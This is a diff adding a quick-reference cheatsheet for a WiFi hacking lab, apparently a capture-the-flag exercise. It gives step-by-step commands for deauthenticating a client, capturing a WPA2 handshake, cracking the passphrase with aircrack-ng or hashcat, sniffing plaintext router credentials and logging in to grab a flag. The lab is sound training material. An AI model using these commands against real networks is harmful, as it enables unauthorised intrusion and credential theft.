@@ -1,0 +1,135 @@
+=====================================================
+  WiFi Hacking Lab — Quick Reference Cheatsheet
+=====================================================
+
+YOUR INTERFACES: wlan1 through wlan9 (9 interfaces)
+  - wlan0 = AP (in AP container, not visible here)
+  - wlan1-wlan9 = YOURS
+
+TARGET:
+  - SSID: CorpNet
+  - Security: WPA2-PSK
+  - Channel: 6
+  - Gateway: 10.0.0.1
+
+=====================================================
+STEP-BY-STEP ATTACK GUIDE
+=====================================================
+
+--- 1. RECON: List your interfaces ---
+  iw dev
+  iwconfig
+  rfkill list
+  rfkill unblock all
+
+--- 2. MONITOR MODE ---
+  # Option A: airmon-ng
+  airmon-ng start wlan1
+
+  # Option B: manual
+  ip link set wlan1 down
+  iw dev wlan1 set type monitor
+  ip link set wlan1 up
+
+--- 3. SCAN FOR NETWORKS ---
+  airodump-ng wlan1mon        # (or wlan1 if manual)
+  # Note the BSSID & channel of CorpNet
+
+--- 4. CAPTURE HANDSHAKE (Deauth Attack) ---
+  # The client connects ONCE and stays connected.
+  # YOU must deauth it to force a reconnect & capture the handshake.
+
+  # Terminal 1 — capture on target channel
+  airodump-ng -c 6 --bssid <AP_BSSID> -w /opt/loot/capture wlan1mon
+
+  # Terminal 2 — deauth the client (it will auto-reconnect)
+  aireplay-ng -0 10 -a <AP_BSSID> wlan1mon
+
+  # Wait for "WPA handshake: <BSSID>" in airodump-ng output
+
+--- 5. CRACK THE PASSWORD ---
+  # aircrack-ng
+  aircrack-ng -w /opt/wordlists/rockyou-top10k.txt /opt/loot/capture-01.cap
+
+  # Or hashcat (convert first)
+  hcxpcapngtool /opt/loot/capture-01.cap -o /opt/loot/hash.22000
+  hashcat -m 22000 /opt/loot/hash.22000 /opt/wordlists/rockyou-top10k.txt
+
+--- 6. CONNECT TO THE NETWORK ---
+  # Switch interface back to managed mode
+  airmon-ng stop wlan1mon
+  # Or manually:
+  ip link set wlan1 down
+  iw dev wlan1 set type managed
+  ip link set wlan1 up
+
+  # Connect with the cracked password
+  wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet" "<CRACKED_PASS>") -B
+  dhclient wlan1
+
+--- 7. SNIFF CREDENTIALS WITH WIRESHARK ---
+  # The client POSTs admin/admin to the router every 30s over HTTP
+  # Capture on another monitor interface or on managed after connecting:
+
+  # Option A: tcpdump (look for POST to /login)
+  tcpdump -i wlan2 -A -s0 port 80 | grep -A5 "POST /login"
+
+  # Option B: tshark
+  tshark -i wlan2 -Y "http.request.method == POST" -T fields \
+    -e http.host -e http.request.uri -e urlencoded-form.value
+
+  # Option C: Wireshark GUI (if X11 available)
+  # Filter: http.request.method == "POST"
+  # Follow HTTP stream to see username=admin&password=admin
+
+--- 8. ACCESS THE ROUTER ---
+  curl http://10.0.0.1/
+  # Login with the creds you sniffed: admin / admin
+  # Find the flag on the dashboard!
+
+  curl -c /tmp/c -b /tmp/c -L -X POST \
+    -d "username=admin&password=admin" http://10.0.0.1/login
+  curl -b /tmp/c http://10.0.0.1/dashboard | grep FLAG
+
+=====================================================
+INTERFACE MODE SWITCHING
+=====================================================
+
+  # Managed (default, for connecting to APs)
+  ip link set wlanX down
+  iw dev wlanX set type managed
+  ip link set wlanX up
+
+  # Monitor (for sniffing/injection)
+  ip link set wlanX down
+  iw dev wlanX set type monitor
+  ip link set wlanX up
+
+  # Ad-Hoc (peer-to-peer)
+  ip link set wlanX down
+  iw dev wlanX set type ibss
+  ip link set wlanX up
+  iw dev wlanX ibss join TestNet 2412  # freq in MHz
+
+  # Mesh
+  ip link set wlanX down
+  iw dev wlanX set type mesh
+  ip link set wlanX up
+  iw dev wlanX mesh join TestMesh
+
+=====================================================
+USEFUL COMMANDS
+=====================================================
+
+  iw dev                     # list all wireless interfaces
+  iw phy                     # list all physical radios
+  iw dev wlanX info          # interface details
+  iw dev wlanX scan          # scan for APs (managed mode)
+  iwconfig                   # legacy wireless info
+  rfkill list                # check for blocked interfaces
+  rfkill unblock all         # unblock everything
+  macchanger -r wlanX        # randomize MAC
+  tcpdump -i wlanX -w out.pcap  # raw packet capture
+  tshark -i wlanX            # wireshark CLI
+
+=====================================================
